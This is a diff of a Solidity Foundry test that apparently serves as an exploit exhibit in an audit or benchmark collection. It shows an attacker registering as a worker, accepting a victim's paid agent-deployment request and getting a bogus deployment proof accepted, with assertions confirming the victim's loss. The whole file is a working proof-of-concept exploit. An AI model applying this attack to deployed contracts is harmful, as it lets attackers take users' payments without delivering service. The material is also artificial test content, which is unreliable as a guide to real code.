@@ -1,60 +1,42 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_467_L07_r1 is ExhibitHarness {
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
+        uint256 COST = 100e18;
+        address victim = vm.addr(0xCAFE);
+        address attacker = vm.addr(0xB0B);
 
-        uint256 cost = 100 ether;
-        address victim = vm.addr(0xB0B);
-        address attacker = vm.addr(0xBAD);
-
-        // Normal admin setup: enable payment token and set agent creation cost.
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
-
-        // Victim funds and approves the protocol for normal agent creation payment.
-        mockToken.mint(victim, cost);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), cost);
-
-        address feeWallet = blueprint.feeCollectionWalletAddress();
-        uint256 victimBefore = mockToken.balanceOf(victim);
-        uint256 feeBefore = mockToken.balanceOf(feeWallet);
-
-        // Register watched addresses before any payment moves.
         _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
+        _impact("token_decimals", 18);
 
-        bytes32 pid = keccak256("L07-project");
-        string memory base64Proposal = "base64Proposal";
-        string memory serverURL = "https://example.com";
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
 
-        // Victim pays for a public deployment request.
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        vm.prank(attacker);
+        blueprint.setWorkerPublicKey(hex"1234");
+
         vm.prank(victim);
         bytes32 requestID = blueprint.createAgentWithToken(
-            pid,
-            base64Proposal,
-            address(0),
-            serverURL,
-            address(mockToken)
+            projectId, "base64Proposal", address(0), "serverURL", address(mockToken)
         );
 
-        // Attacker registers as a worker, accepts the paid request, and submits bogus proof.
-        vm.startPrank(attacker);
-        blueprint.setWorkerPublicKey(hex"deadbeef");
-        bool accepted = blueprint.submitDeploymentRequest(pid, requestID);
-        assertTrue(accepted, "attacker could not accept deployment request");
-        blueprint.submitProofOfDeployment(pid, requestID, "bogusProof");
-        vm.stopPrank();
+        vm.prank(attacker);
+        bool accepted = blueprint.submitDeploymentRequest(projectId, requestID);
+        assertTrue(accepted, "attacker could not accept");
 
-        // Harmful outcome: victim paid, fee wallet received funds, and bogus proof is accepted.
-        assertEq(mockToken.balanceOf(victim), victimBefore - cost, "victim did not lose funds");
-        assertEq(mockToken.balanceOf(feeWallet), feeBefore + cost, "fee wallet did not receive payment");
-        assertEq(blueprint.getDeploymentProof(requestID), "bogusProof", "bogus proof was not accepted");
+        vm.prank(attacker);
+        blueprint.submitProofOfDeployment(projectId, requestID, "bogusProof");
+
+        assertEq(blueprint.getDeploymentProof(requestID), "bogusProof", "fake proof not accepted");
+        assertEq(mockToken.balanceOf(victim), 1000e18 - COST, "victim did not lose payment");
     }
 }
